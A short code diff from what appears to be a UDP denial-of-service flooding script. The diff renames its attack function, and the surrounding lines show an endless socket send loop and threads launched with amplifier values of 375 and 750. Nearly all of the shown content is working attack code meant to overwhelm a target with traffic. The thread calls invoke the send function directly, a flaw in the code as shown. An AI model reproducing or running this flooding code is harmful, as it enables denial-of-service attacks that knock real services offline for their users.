@@ -16,7 +16,7 @@ def send_packet(amplifier):
         while True: s.send(b"\x99" * amplifier)
     except: return s.close()
 
-def attack_HQ():
+def attack():
     if method == 'UDP-Flood':
         for sequence in range(loops):
             threading.Thread(target=send_packet(375), daemon=True).start()
@@ -29,6 +29,6 @@ def attack_HQ():
             threading.Thread(target=send_packet(750), daemon=True).start()
 
 
-attack_HQ()
+attack()
         
 
